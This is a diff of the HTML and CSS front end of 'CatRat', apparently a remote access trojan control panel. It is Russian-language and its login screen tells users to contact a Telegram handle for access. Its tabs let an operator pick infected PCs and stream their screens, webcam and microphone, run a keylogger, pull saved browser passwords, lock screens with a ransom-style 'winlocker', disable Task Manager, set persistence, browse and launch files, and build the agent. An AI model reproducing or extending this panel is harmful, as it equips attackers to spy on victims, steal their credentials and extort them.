@@ -1,1959 +1,909 @@
 <!DOCTYPE html>
 <html lang="ru">
-
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>CatRat // Web-Rat</title>
-  <link rel="icon" type="image/png" sizes="32x32" href="/logo.png" />
+  <title>CatRat // Web Panel</title>
   <style>
     :root {
       --bg: #0b0d10;
-      --panel: #11141a;
-      --panel-2: #161b22;
-      --border: #232a35;
-      --accent: #7c5cff;
-      --accent-soft: rgba(124, 92, 255, 0.16);
+      --panel: #11151b;
+      --panel-2: #161b23;
+      --border: #242b38;
       --text: #e6ebf2;
-      --muted: #7f8a9c;
+      --muted: #8f9bb0;
+      --accent: #7c5cff;
+      --accent-2: #6342f5;
       --danger: #e5484d;
+      --ok: #2ecc71;
     }
 
     * {
       box-sizing: border-box;
-      font-family: "Segoe UI", Tahoma, sans-serif;
     }
 
     body {
       margin: 0;
+      font-family: "Segoe UI", system-ui, -apple-system, sans-serif;
       background: var(--bg);
       color: var(--text);
-      font-size: 13px;
+      min-height: 100vh;
     }
 
-    .hidden {
-      display: none !important;
+    .splash-wrap {
+      position: fixed;
+      inset: 0;
+      background: var(--bg);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      flex-direction: column;
+      z-index: 9999;
     }
 
-    .auth-wrap {
-      width: 320px;
-      max-width: calc(100% - 24px);
-      margin: 110px auto;
-      background: var(--panel);
-      border: 1px solid var(--border);
-      border-top: 2px solid var(--accent);
-      padding: 18px;
+    .splash-caption {
+      font-size: 18px;
+      font-weight: 700;
+      letter-spacing: 1px;
+      color: var(--text);
     }
 
-    .auth-title {
-      font-size: 12px;
-      letter-spacing: 1.4px;
-      text-transform: uppercase;
-      color: var(--muted);
-      margin-bottom: 12px;
-      word-break: break-word;
+    .toast-box {
+      position: fixed;
+      top: 16px;
+      right: 16px;
+      z-index: 9000;
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+      max-width: 360px;
     }
 
-    input,
-    select,
-    button {
-      width: 100%;
-      padding: 8px 10px;
-      margin-top: 8px;
+    .toast-item {
       background: var(--panel-2);
       border: 1px solid var(--border);
       color: var(--text);
-      font-size: 12px;
+      padding: 10px 14px;
+      border-radius: 8px;
+      font-size: 13px;
+      box-shadow: 0 8px 24px rgba(0, 0, 0, 0.45);
+    }
+
+    .auth-wrap {
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+    }
+
+    .auth-card {
+      width: 100%;
+      max-width: 400px;
+      background: var(--panel);
+      border: 1px solid var(--border);
+      border-top: 3px solid var(--accent);
+      border-radius: 10px;
+      padding: 22px;
+      display: flex;
+      flex-direction: column;
+      gap: 12px;
+    }
+
+    .auth-title {
+      font-size: 14px;
+      font-weight: 700;
+      line-height: 1.45;
+      color: var(--text);
+      text-transform: uppercase;
+      letter-spacing: 0.4px;
+    }
+
+    input, select, textarea {
+      width: 100%;
+      background: var(--bg);
+      color: var(--text);
+      border: 1px solid var(--border);
+      border-radius: 7px;
+      padding: 10px 12px;
+      font-size: 13px;
       outline: none;
     }
 
-    input:focus,
-    select:focus {
+    input:focus, select:focus, textarea:focus {
       border-color: var(--accent);
     }
 
     button {
-      cursor: pointer;
       background: var(--panel-2);
-      border: 1px solid var(--border);
       color: var(--text);
-      touch-action: manipulation;
+      border: 1px solid var(--border);
+      border-radius: 7px;
+      padding: 10px 14px;
+      font-size: 13px;
+      font-weight: 600;
+      cursor: pointer;
     }
 
     button:hover {
       border-color: var(--accent);
-      background: var(--accent-soft);
     }
 
     button.primary {
       background: var(--accent);
       border-color: var(--accent);
       color: #fff;
-      font-weight: 600;
     }
 
     button.primary:hover {
-      opacity: 0.92;
+      background: var(--accent-2);
     }
 
     button.danger {
-      border-color: rgba(229, 72, 77, 0.5);
-      color: #ff8b8f;
-    }
-
-    button.danger:hover {
       background: rgba(229, 72, 77, 0.16);
+      border-color: var(--danger);
+      color: #ff9fa2;
     }
 
-    .topbar {
-      min-height: 38px;
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      padding: 6px 14px;
-      background: var(--panel);
-      border-bottom: 1px solid var(--border);
-      font-size: 12px;
-      gap: 8px;
-      flex-wrap: wrap;
+    .err {
+      color: #ff7b80;
+      font-size: 13px;
+      min-height: 18px;
     }
 
-    .brand {
-      display: flex;
-      align-items: center;
-      gap: 8px;
-      font-weight: 600;
-      letter-spacing: 0.8px;
+    .ok-msg {
+      color: #5ee69c;
+      font-size: 13px;
+      min-height: 18px;
     }
 
-    .dot {
-      width: 7px;
-      height: 7px;
-      background: var(--accent);
-      display: inline-block;
+    .app-wrap {
+      display: none;
+      min-height: 100vh;
     }
 
-    .top-actions {
-      display: flex;
-      gap: 8px;
-      align-items: center;
-      flex-wrap: wrap;
-    }
-
-    .top-actions button {
-      width: auto;
-      margin-top: 0;
-      padding: 4px 10px;
-    }
-
-    .shell {
-      display: grid;
-      grid-template-columns: 185px 1fr;
-      min-height: calc(100vh - 38px);
-    }
-
-    .nav {
+    .sidebar {
+      width: 210px;
+      flex-shrink: 0;
       background: var(--panel);
       border-right: 1px solid var(--border);
-      padding: 10px 8px;
+      display: flex;
+      flex-direction: column;
+      padding: 12px 8px;
+      gap: 6px;
     }
 
-    .nav-group {
-      font-size: 10px;
-      text-transform: uppercase;
-      letter-spacing: 1.2px;
-      color: var(--muted);
-      padding: 8px 8px 4px;
+    .status-badge {
+      padding: 8px 10px;
+      border-radius: 7px;
+      font-size: 12px;
+      font-weight: 700;
+      text-align: center;
+      margin-bottom: 6px;
+      background: rgba(229, 72, 77, 0.16);
+      color: #ff8b8f;
+      border: 1px solid rgba(229, 72, 77, 0.4);
     }
 
-    .nav button {
-      margin-top: 2px;
+    .status-badge.online {
+      background: rgba(46, 204, 113, 0.15);
+      color: #6ef0a4;
+      border-color: rgba(46, 204, 113, 0.4);
+    }
+
+    .nav-btn {
+      width: 100%;
       text-align: left;
       background: transparent;
-      border-color: transparent;
+      border: 1px solid transparent;
       color: var(--muted);
-      padding: 7px 10px;
+      padding: 9px 10px;
+      border-radius: 7px;
+      font-size: 13px;
     }
 
-    .nav button:hover {
+    .nav-btn:hover {
       color: var(--text);
       background: var(--panel-2);
     }
 
-    .nav button.active {
+    .nav-btn.active {
       color: var(--text);
-      background: var(--accent-soft);
-      border-left: 2px solid var(--accent);
+      background: rgba(124, 92, 255, 0.18);
+      border-color: rgba(124, 92, 255, 0.45);
     }
 
-    .main {
+    .main-col {
+      flex: 1;
       padding: 16px;
+      display: flex;
+      flex-direction: column;
+      gap: 14px;
       min-width: 0;
     }
 
-    .box {
+    .top-bar {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      justify-content: space-between;
+      gap: 10px;
       background: var(--panel);
       border: 1px solid var(--border);
-      padding: 14px;
-      margin-bottom: 12px;
+      border-radius: 9px;
+      padding: 10px 14px;
     }
 
-    .box-head {
-      font-size: 11px;
+    .target-controls {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      gap: 8px;
+    }
+
+    .card {
+      background: var(--panel);
+      border: 1px solid var(--border);
+      border-radius: 9px;
+      padding: 16px;
+      display: none;
+      flex-direction: column;
+      gap: 12px;
+      max-width: 920px;
+    }
+
+    .card.active {
+      display: flex;
+    }
+
+    .card-title {
+      font-size: 13px;
+      font-weight: 700;
       text-transform: uppercase;
-      letter-spacing: 1px;
+      letter-spacing: 0.4px;
       color: var(--muted);
-      border-bottom: 1px solid var(--border);
-      padding-bottom: 8px;
-      margin-bottom: 12px;
     }
 
-    .grid-2 {
-      display: grid;
-      grid-template-columns: repeat(2, minmax(180px, 1fr));
-      gap: 10px;
-    }
-
-    .grid-3 {
-      display: grid;
-      grid-template-columns: repeat(3, minmax(140px, 1fr));
+    .row-flex {
+      display: flex;
+      flex-wrap: wrap;
       gap: 8px;
-    }
-
-    .grid-4 {
-      display: grid;
-      grid-template-columns: repeat(4, minmax(120px, 1fr));
-      gap: 8px;
-    }
-
-    .grid-4 button,
-    .grid-3 button,
-    .grid-2 button {
-      margin-top: 0;
+      align-items: center;
     }
 
     .screen-box {
-      position: relative;
-      margin-top: 12px;
-      min-height: 280px;
-      background: #07090c;
-      border: 1px solid var(--border);
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      padding: 8px;
-      overflow: hidden;
-    }
-
-    #liveCanvas {
-      max-width: 100%;
-      max-height: 420px;
-      display: block;
-      background: #050608;
-      touch-action: none;
-      cursor: crosshair;
-    }
-
-    .cam-mini-win {
-      position: absolute;
-      right: 12px;
-      bottom: 12px;
-      width: 240px;
-      background: #0b0d10;
-      border: 1px solid var(--border);
-      box-shadow: 0 8px 24px rgba(0, 0, 0, 0.65);
-      z-index: 10;
-    }
-
-    .cam-mini-head {
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      padding: 4px 8px;
-      background: var(--panel-2);
-      border-bottom: 1px solid var(--border);
-      font-size: 11px;
-    }
-
-    #btnCloseCamWin {
-      width: auto;
-      margin: 0;
-      padding: 1px 6px;
-      font-size: 11px;
-      line-height: 1.2;
-    }
-
-    #camPreviewImg {
-      display: block;
       width: 100%;
-      height: 150px;
-      object-fit: cover;
-      background: #050608;
-    }
-
-    .watch-bar {
-      margin-top: 10px;
-      display: flex;
-      gap: 8px;
-      flex-wrap: wrap;
-      align-items: center;
-    }
-
-    .watch-bar button,
-    .watch-bar select,
-    .watch-bar input {
-      width: auto;
-      margin-top: 0;
-    }
-
-    .remote-pad {
-      margin-top: 10px;
-      background: var(--panel-2);
+      min-height: 320px;
+      background: #060709;
       border: 1px solid var(--border);
-      padding: 10px;
-    }
-
-    .remote-row {
+      border-radius: 8px;
       display: flex;
-      gap: 8px;
-      flex-wrap: wrap;
-      align-items: center;
-      margin-top: 8px;
-    }
-
-    .remote-row:first-child {
-      margin-top: 0;
-    }
-
-    .remote-row button {
-      width: auto;
-      margin-top: 0;
-      padding: 6px 10px;
-    }
-
-    .remote-row input {
-      flex: 1;
-      min-width: 160px;
-      margin-top: 0;
-    }
-
-    .square-out {
-      margin-top: 12px;
-      max-width: 780px;
-      min-height: 180px;
-      max-height: 360px;
-      overflow: auto;
-      background: #07090c;
-      border: 1px solid var(--border);
-      padding: 10px;
-    }
-
-    .proc-row,
-    .fs-row {
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      gap: 8px;
-      padding: 6px 6px;
-      border-bottom: 1px solid #161b22;
-    }
-
-    .fs-name {
-      cursor: pointer;
-      flex: 1;
-      overflow: hidden;
-      text-overflow: ellipsis;
-      white-space: nowrap;
-    }
-
-    .splash-screen {
-      position: fixed;
-      inset: 0;
-      z-index: 2000;
-      background: rgba(11, 13, 16, 0.96);
-      display: flex;
-      flex-direction: column;
       align-items: center;
       justify-content: center;
-      padding: 24px;
-      opacity: 1;
-      visibility: visible;
-      transition: opacity 0.9s ease, visibility 0.9s ease;
+      overflow: hidden;
     }
 
-    .splash-screen.fade-out {
-      opacity: 0;
-      visibility: hidden;
-      pointer-events: none;
-    }
-
-    .splash-caption {
-      margin-top: 16px;
-      font-size: 15px;
-      letter-spacing: 0.6px;
-      color: var(--text);
-      text-align: center;
-      max-width: 90vw;
-    }
-
-    .fs-name.dir-item {
-      color: #9b87ff;
-      font-weight: 600;
-    }
-
-    .fs-actions {
-      display: flex;
-      gap: 6px;
-      flex-wrap: wrap;
-    }
-
-    .x-btn {
-      width: auto !important;
-      margin-top: 0 !important;
-      padding: 3px 8px !important;
-    }
-
-    .toast-box {
-      position: fixed;
-      right: 14px;
-      bottom: 14px;
-      z-index: 999;
-      display: flex;
-      flex-direction: column;
-      gap: 6px;
-      max-width: 300px;
-    }
-
-    .toast-item {
-      background: var(--panel);
-      border: 1px solid var(--accent);
-      padding: 8px 12px;
-      font-size: 12px;
-      box-shadow: 0 6px 20px rgba(0, 0, 0, 0.55);
+    .screen-box img {
+      max-width: 100%;
+      max-height: 70vh;
+      display: block;
     }
 
     table {
       width: 100%;
       border-collapse: collapse;
-      margin-top: 10px;
-      font-size: 12px;
+      font-size: 13px;
     }
 
-    th,
-    td {
+    th, td {
       border: 1px solid var(--border);
-      padding: 6px 8px;
+      padding: 8px 10px;
       text-align: left;
     }
 
     th {
       background: var(--panel-2);
       color: var(--muted);
-      font-weight: 600;
     }
 
-    .err {
-      color: var(--danger);
-      margin-top: 8px;
+    .log-box {
+      background: #07090c;
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      padding: 10px;
+      font-family: Consolas, monospace;
       font-size: 12px;
+      min-height: 160px;
+      max-height: 340px;
+      overflow-y: auto;
+      white-space: pre-wrap;
     }
 
-    .ok-msg {
-      color: #9b87ff;
-      margin-top: 8px;
-      font-size: 12px;
-      word-break: break-all;
+    .check-row {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      font-size: 13px;
+      color: var(--muted);
     }
 
-    @media (max-width: 900px) {
-      .shell {
-        grid-template-columns: 1fr;
-      }
-
-      .nav {
-        border-right: none;
-        border-bottom: 1px solid var(--border);
-        display: flex;
-        flex-wrap: wrap;
-        gap: 4px;
-        padding: 8px;
-      }
-
-      .nav-group {
-        display: none;
-      }
-
-      .nav button {
-        width: auto;
-        margin-top: 0;
-        padding: 6px 9px;
-        font-size: 11px;
-        border-left: none !important;
-        border: 1px solid var(--border);
-      }
-
-      .nav button.active {
-        border-color: var(--accent);
-      }
-
-      .grid-4,
-      .grid-3 {
-        grid-template-columns: repeat(2, minmax(120px, 1fr));
-      }
-
-      .square-out {
-        max-width: 100%;
-      }
-    }
-
-    @media (max-width: 600px) {
-      body {
-        font-size: 14px;
-      }
-
-      .auth-wrap {
-        margin: 48px auto;
-        padding: 14px;
-      }
-
-      .main {
-        padding: 10px;
-      }
-
-      .box {
-        padding: 10px;
-      }
-
-      .grid-2,
-      .grid-3,
-      .grid-4 {
-        grid-template-columns: 1fr;
-      }
-
-      .screen-box {
-        min-height: 190px;
-      }
-
-      #liveCanvas {
-        max-height: 260px;
-      }
-
-      .cam-mini-win {
-        width: 170px;
-      }
-
-      #camPreviewImg {
-        height: 110px;
-      }
-
-      table {
-        display: block;
-        overflow-x: auto;
-        white-space: nowrap;
-      }
-
-      .proc-row,
-      .fs-row {
-        flex-wrap: wrap;
-      }
-    }
-
-    @media (min-width: 1440px) {
-      .shell {
-        grid-template-columns: 220px 1fr;
-      }
-
-      .main {
-        padding: 20px 24px;
-      }
-
-      #liveCanvas {
-        max-height: 560px;
-      }
+    .check-row input[type="checkbox"] {
+      width: auto;
     }
   </style>
 </head>
-
 <body>
-  <div id="splashScreen" class="splash-screen">
+  <div id="splashScreen" class="splash-wrap">
     <div class="splash-caption">CAT-RAT // CyberOff</div>
   </div>
   <div id="toastBox" class="toast-box"></div>
 
   <div id="loginView" class="auth-wrap">
-    <div class="auth-title">Cat-Rat Что бы зайти напишите Telegram:@CyberOffs</div>
-    <input id="loginInput" type="text" placeholder="Login" autocomplete="off" />
-    <input id="passInput" type="password" placeholder="Password" autocomplete="off" />
-    <button id="loginBtn" class="primary">Connect</button>
-    <div id="loginErr" class="err"></div>
+    <div class="auth-card">
+      <div class="auth-title">Cat-Rat Что бы зайти напишите Telegram:@CyberOffs</div>
+      <input id="loginInput" type="text" placeholder="Login" autocomplete="off" />
+      <input id="passInput" type="password" placeholder="Password" autocomplete="off" />
+      <button id="loginBtn" class="primary">Connect</button>
+      <div id="loginErr" class="err"></div>
+    </div>
   </div>
 
-  <div id="appView" class="hidden">
-    <div class="topbar">
-      <div class="brand"><span class="dot"></span><span>Cat-Rat</span></div>
-      <div class="top-actions">
-        <span id="userBadge" style="color:var(--muted);"></span>
-        <button id="adminNavBtn" class="hidden">Admin</button>
-        <button id="logoutBtn" class="danger">Disconnect</button>
+  <div id="appView" class="app-wrap">
+    <aside class="sidebar">
+      <div id="connStatus" class="status-badge">Disconnect</div>
+      <button class="nav-btn active" data-tab="tab-watch">1. Слежка</button>
+      <button class="nav-btn" data-tab="tab-pranks">2. Прикол</button>
+      <button class="nav-btn" data-tab="tab-locker">3. Винлокер</button>
+      <button class="nav-btn" data-tab="tab-server">4. Сервер</button>
+      <button class="nav-btn" data-tab="tab-actions">5. Действия</button>
+      <button class="nav-btn" data-tab="tab-keylog">6. Кейлог</button>
+      <button class="nav-btn" data-tab="tab-pass">7. Пароли</button>
+      <button class="nav-btn" data-tab="tab-open">8. Открытия файлов</button>
+      <button class="nav-btn" data-tab="tab-files">9. Файлы</button>
+      <button class="nav-btn" data-tab="tab-admin">10. Панель</button>
+            <button class="nav-btn" data-tab="tab-errors">11. Ошибки</button>
+      <button class="nav-btn" data-tab="tab-build">12. Билд</button>
+    </aside>
+
+    <main class="main-col">
+      <div class="top-bar">
+        <div class="target-controls">
+          <select id="targetSelect" style="width: 240px;">
+            <option value="">-- Выберите ПК --</option>
+          </select>
+          <button id="refreshTargetsBtn">Обновить список</button>
+          <span id="sessionUserLabel" style="font-size: 12px; color: var(--muted);"></span>
+        </div>
+        <button id="logoutBtn" class="danger">Выйти</button>
       </div>
-    </div>
 
-    <div class="shell">
-      <div class="nav">
-        <div class="nav-group">CatRat Panel</div>
-        <button class="tab-btn active" data-tab="tWatch">1. Слежка</button>
-        <button class="tab-btn" data-tab="tPranks">2. Прикол</button>
-        <button class="tab-btn" data-tab="tLocker">3. Винлокер</button>
-        <button class="tab-btn" data-tab="tServer">4. Сервер</button>
-        <button class="tab-btn" data-tab="tActions">5. Действия</button>
-        <button class="tab-btn" data-tab="tKeylog">6. Кейлог</button>
-        <button class="tab-btn" data-tab="tPass">7. Пароли</button>
-        <button class="tab-btn" data-tab="tOpenFile">8. Открытия файлов</button>
-        <button class="tab-btn" data-tab="tFiles">9. Файлы</button>
-        <button class="tab-btn" data-tab="tPanel">10. Панель</button>
-        <button class="tab-btn" data-tab="tErrors">11. Ошибки</button>
-        <button class="tab-btn" data-tab="tBuild">12. Билд</button>
-      </div>
-
-      <div class="main">
-        <!-- 1. Слежка -->
-        <div id="tWatch" class="box tab-box">
-          <div class="box-head">1. Слежка (Live Screen)</div>
-          <select id="watchTarget">
-            <option value="">-- Выберите юзера --</option>
-          </select>
-
-          <div id="watchActions" class="watch-bar hidden">
-            <select id="streamMon">
-              <option value="1">Монитор 1</option>
-              <option value="2">Монитор 2</option>
-              <option value="3">Монитор 3</option>
-            </select>
-            <select id="streamQuality">
-              <option value="35">Качество 35%</option>
-              <option value="50" selected>Качество 50%</option>
-              <option value="75">Качество 75%</option>
-            </select>
-            <select id="streamFps">
-              <option value="3">3 FPS</option>
-              <option value="6">6 FPS</option>
-              <option value="10">10 FPS</option>
-              <option value="20">20 FPS</option>
-              <option value="25">25 FPS</option>
-              <option value="30">30 FPS</option>
-              <option value="60" selected>60 FPS</option>
-            </select>
-            <button id="btnSnapshot">Скриншот</button>
-            <button id="btnCam">Включить веб кам</button>
-            <button id="btnAudioPc">Звук ПК</button>
-            <button id="btnAudioMic">Микрофон</button>
-            <button id="btnPcCtrl">Управлять ПК</button>
-            <button id="btnMonToggle">Отключить монитор</button>
-          </div>
-
-          <div id="watchFrame" class="screen-box hidden">
-            <canvas id="liveCanvas" width="960" height="540"></canvas>
-            <div id="camMiniWin" class="cam-mini-win hidden">
-              <div class="cam-mini-head">
-                <span>Webcam</span>
-                <button id="btnCloseCamWin" type="button">✕</button>
-              </div>
-              <img id="camPreviewImg" alt="Webcam" />
-            </div>
-          </div>
-
-          <div id="audioStatusMsg" class="ok-msg hidden"></div>
-
-          <div id="remoteInputPad" class="remote-pad hidden">
-            <div class="remote-row">
-              <button id="btnLeftClick" class="primary">Клик ЛКМ</button>
-              <button id="btnRightClick">Клик ПКМ</button>
-              <button id="btnKeyEnter">Enter</button>
-              <button id="btnKeyEsc">Esc</button>
-              <button id="btnKeyBack">Backspace</button>
-              <button id="btnKeySpace">Space</button>
-              <button id="btnKeyTab">Tab</button>
-              <button id="btnKeyAltF4" class="danger">Alt+F4</button>
-              <label style="display:flex; align-items:center; gap:6px; color:var(--muted); margin-top:0;">
-                <input id="chkBlockLocalInput" type="checkbox" style="width:auto; margin:0;" />
-                <span>Блокировать локальный ввод</span>
-              </label>
-            </div>
-            <div class="remote-row">
-              <input id="remoteTypeInput" type="text" placeholder="Текст для отправки с клавиатуры (ПК или телефон)"
-                autocomplete="off" />
-              <button id="btnSendType" class="primary">Отправить текст</button>
-            </div>
-            <div id="remoteCtrlHint" class="ok-msg">Режим управления ПК выключен. Нажмите «Управлять ПК» для мыши и
-              клавиатуры.</div>
-          </div>
+      <!-- 1. Слежка -->
+      <section id="tab-watch" class="card active">
+        <div class="card-title">1. Слежка (Live Screen)</div>
+        <div class="row-flex">
+          <button id="startScreenBtn" class="primary">Старт экран</button>
+          <button id="stopScreenBtn">Стоп экран</button>
+          <button id="snapshotBtn">Скриншот</button>
+          <button id="webcamOnBtn">Камера ВКЛ</button>
+          <button id="webcamOffBtn">Камера ВЫКЛ</button>
         </div>
-
-        <!-- 2. Прикол -->
-        <div id="tPranks" class="box tab-box hidden">
-          <div class="box-head">2. Прикол (на ПК юзера)</div>
-          <select id="prankTarget">
-            <option value="">-- Выберите юзера --</option>
-          </select>
-          <div class="grid-2" style="margin-top:10px;">
-            <div class="box" style="margin-bottom:0;">
-              <button id="btnShake">Тряска экрана</button>
-              <select id="shakeSec">
-                <option value="3">3 сек</option>
-                <option value="5">5 сек</option>
-                <option value="10">10 сек</option>
-                <option value="20">20 сек</option>
-                <option value="30">30 сек</option>
-                <option value="60">1 минута</option>
-              </select>
-            </div>
-            <div class="box" style="margin-bottom:0;">
-              <button id="btnInvert">Инверсия экрана</button>
-              <select id="invertSec">
-                <option value="3">3 сек</option>
-                <option value="5">5 сек</option>
-                <option value="10">10 сек</option>
-                <option value="20">20 сек</option>
-                <option value="30">30 сек</option>
-                <option value="60">1 минута</option>
-              </select>
-            </div>
-          </div>
-          <div class="grid-2" style="margin-top:10px;">
-            <button id="btnRotate">Повернуть экран на 180° (ПК)</button>
-            <select id="rotDeg">
-              <option value="180">180°</option>
-              <option value="90">90°</option>
-              <option value="270">270°</option>
-              <option value="0">0° (норма)</option>
-            </select>
-          </div>
+        <div class="screen-box">
+          <img id="liveScreenImg" alt="Live stream" />
         </div>
+      </section>
 
-        <!-- 3. Винлокер -->
-        <div id="tLocker" class="box tab-box hidden">
-          <div class="box-head">3. Винлокер (выберите юзера или всех)</div>
-          <select id="lockerTarget">
-            <option value="">-- Выберите юзера --</option>
-          </select>
-          <input id="lockText" type="text" placeholder="Текст для винлокера" />
-          <div class="grid-2" style="margin-top:8px;">
-            <button id="btnLock" class="primary">Заблокировать</button>
-            <button id="btnUnlock">Разблокировать</button>
-          </div>
-          <input id="lockPass" type="password"
-            placeholder="Пароль разблокировки (если пусто — разблокирует только панель)" />
+      <!-- 2. Прикол -->
+      <section id="tab-pranks" class="card">
+        <div class="card-title">2. Прикол</div>
+        <input id="popupTitle" type="text" placeholder="Заголовок окна" value="Ошибка" />
+        <input id="popupText" type="text" placeholder="Текст сообщения" value="System failure" />
+        <input id="popupCount" type="number" min="1" max="100" value="1" />
+        <div class="row-flex">
+          <button id="sendPopupBtn" class="primary">Показать окно</button>
+          <button id="shakeBtn">Тряска экрана (5с)</button>
+          <button id="invertBtn">Инверсия экрана (5с)</button>
         </div>
+        <input id="speakTextInput" type="text" placeholder="Текст для озвучки" />
+        <button id="speakBtn">Озвучить</button>
+      </section>
 
-        <!-- 4. Сервер -->
-        <div id="tServer" class="box tab-box hidden">
-          <div class="box-head">4. Сервер / Агент на ПК юзера</div>
-          <select id="serverTarget">
-            <option value="">-- Выберите юзера --</option>
-          </select>
-          <button id="btnDisableTaskmgr">Запретить диспетчер задач</button>
-          <button id="btnImmortal">Неубиваемость: ВЫКЛ</button>
-          <p id="immortalNote" style="color:var(--muted);">Автозагрузка и копии в ProgramData/Temp/AppData выключены.
-          </p>
-          <button id="btnKillRat" class="danger">Остановить агент на ПК</button>
+      <!-- 3. Винлокер -->
+      <section id="tab-locker" class="card">
+        <div class="card-title">3. Винлокер</div>
+        <input id="lockerText" type="text" placeholder="Текст на экране блокировки" value="Экран заблокирован" />
+        <input id="lockerPass" type="password" placeholder="Пароль разблокировки" />
+        <div class="row-flex">
+          <button id="lockerOnBtn" class="danger">Заблокировать</button>
+          <button id="lockerOffBtn" class="primary">Разблокировать</button>
         </div>
+      </section>
 
-        <!-- 5. Действия -->
-        <div id="tActions" class="box tab-box hidden">
-          <div class="box-head">5. Действия и система (на ПК юзера)</div>
-          <select id="actionTarget">
-            <option value="">-- Выберите юзера --</option>
-          </select>
-          <div class="grid-4" style="margin-top:10px;">
-            <button id="btnTopP">Топ процессы</button>
-            <button id="btnAllP">Все процессы</button>
-            <button id="btnIp">ipconfig</button>
-            <button id="btnNetP">Процессы с инетом</button>
-          </div>
-          <div class="grid-3" style="margin-top:8px;">
-            <button id="btnSysInfo">Инфо ПК / IP / окно</button>
-            <button id="btnClipGet">Прочитать буфер</button>
-            <button id="btnClipSet">Записать в буфер</button>
-          </div>
-          <input id="clipWriteInput" type="text" placeholder="Текст для записи в буфер обмена ПК" />
-          <div class="grid-4" style="margin-top:8px;">
-            <button id="btnLockSession">Блокировка (Win+L)</button>
-            <button id="btnSleepPc">Сон ПК</button>
-            <button id="btnRestartPc" class="danger">Перезагрузка</button>
-            <button id="btnShutdownPc" class="danger">Выключить ПК</button>
-          </div>
-          <div id="actionSquare" class="square-out">Выберите юзера и нажмите действие.</div>
+      <!-- 4. Сервер -->
+      <section id="tab-server" class="card">
+        <div class="card-title">4. Сервер и система</div>
+        <div class="row-flex">
+          <button id="sysInfoBtn" class="primary">Инфо о ПК</button>
+          <button id="ipconfigBtn">IPCONFIG</button>
+          <button id="immortalOnBtn">Автозагрузка ВКЛ</button>
+          <button id="immortalOffBtn">Автозагрузка ВЫКЛ</button>
         </div>
+        <div id="sysInfoBox" class="log-box"></div>
+      </section>
 
-        <!-- 6. Кейлог -->
-        <div id="tKeylog" class="box tab-box hidden">
-          <div class="box-head">6. Кейлог (на ПК юзера)</div>
-          <select id="keylogTarget">
-            <option value="">-- Выберите юзера --</option>
-          </select>
-          <div class="grid-2" style="margin-top:10px;">
-            <button id="btnKlOn" class="primary">Включить кейлог на ПК</button>
-            <button id="btnKlOff">Выключить кейлог на ПК</button>
-          </div>
-          <div id="klLiveBox" class="square-out" style="min-height:110px; max-height:180px;">Логи кейлоггера появятся
-            здесь...</div>
-          <button id="btnKlDl">Скачать логи (.txt)</button>
+      <!-- 5. Действия -->
+      <section id="tab-actions" class="card">
+        <div class="card-title">5. Действия</div>
+        <div class="row-flex">
+          <button id="lockPcBtn">Блокировка сеанса</button>
+          <button id="restartPcBtn">Перезагрузка</button>
+          <button id="shutdownPcBtn" class="danger">Выключение ПК</button>
+          <button id="killRatBtn" class="danger">Выгрузить агента</button>
         </div>
+      </section>
 
-        <!-- 7. Пароли -->
-        <div id="tPass" class="box tab-box hidden">
-          <div class="box-head">7. Пароли (с ПК юзера)</div>
-          <select id="passTarget">
-            <option value="">-- Выберите юзера --</option>
-          </select>
-          <button id="btnGetPass">Узнать пароли с ПК</button>
-          <table>
-            <thead>
-              <tr>
-                <th>№</th>
-                <th>Браузер</th>
-                <th>Ссылка сайта</th>
-                <th>Имя юзера</th>
-                <th>Пароль</th>
-              </tr>
-            </thead>
-            <tbody id="passBody"></tbody>
-          </table>
+      <!-- 6. Кейлог -->
+      <section id="tab-keylog" class="card">
+        <div class="card-title">6. Кейлоггер</div>
+        <div class="row-flex">
+          <button id="klOnBtn" class="primary">Включить кейлог</button>
+          <button id="klOffBtn">Выключить кейлог</button>
+          <button id="klClearBtn">Очистить лог</button>
         </div>
+        <div id="keylogBox" class="log-box"></div>
+      </section>
 
-        <!-- 8. Открытия файлов -->
-        <div id="tOpenFile" class="box tab-box hidden">
-          <div class="box-head">8. Открытия файлов (на ПК юзера)</div>
-          <select id="openTarget">
-            <option value="">-- Выберите юзера --</option>
-          </select>
-          <input id="remoteFilePath" type="text"
-            placeholder="Путь к файлу на ПК юзера (например: C:\Users\Public\report.txt)" />
-          <input id="localUploadFile" type="file" />
-          <button id="btnOpenRemote" class="primary">Открыть файл на ПК</button>
-          <div id="openFileStatus" class="ok-msg"></div>
+      <!-- 7. Пароли -->
+      <section id="tab-pass" class="card">
+        <div class="card-title">7. Пароли браузеров</div>
+        <button id="getPassBtn" class="primary">Запросить пароли</button>
+        <table>
+          <thead>
+            <tr>
+              <th>Браузер</th>
+              <th>URL</th>
+              <th>Логин</th>
+              <th>Пароль</th>
+            </tr>
+          </thead>
+          <tbody id="passTableBody"></tbody>
+        </table>
+      </section>
+
+      <!-- 8. Открытие файлов -->
+      <section id="tab-open" class="card">
+        <div class="card-title">8. Запуск файла на ПК</div>
+        <input id="remoteFilePath" type="text" placeholder="Путь к файлу на ПК (например C:\Windows\System32\calc.exe)" />
+        <button id="openRemoteFileBtn" class="primary">Открыть на ПК</button>
+      </section>
+
+      <!-- 9. Файлы -->
+      <section id="tab-files" class="card">
+        <div class="card-title">9. Файловый менеджер</div>
+        <div class="row-flex">
+          <input id="fsPathInput" type="text" placeholder="Путь (пусто = диски)" style="flex: 1;" />
+          <button id="fsListBtn" class="primary">Открыть путь</button>
+          <button id="fsUpBtn">Вверх</button>
         </div>
+        <div id="fsBox" class="log-box"></div>
+      </section>
 
-        <!-- 9. Файлы -->
-        <div id="tFiles" class="box tab-box hidden">
-          <div class="box-head">9. Файлы (проводник ПК юзера)</div>
-          <select id="filesTarget">
-            <option value="">-- Выберите юзера --</option>
-          </select>
-          <div class="watch-bar">
-            <button id="btnFsRoot">Диски</button>
-            <button id="btnFsUp">Назад</button>
-            <input id="fsSearchInput" type="text" placeholder="Поиск в папке..." />
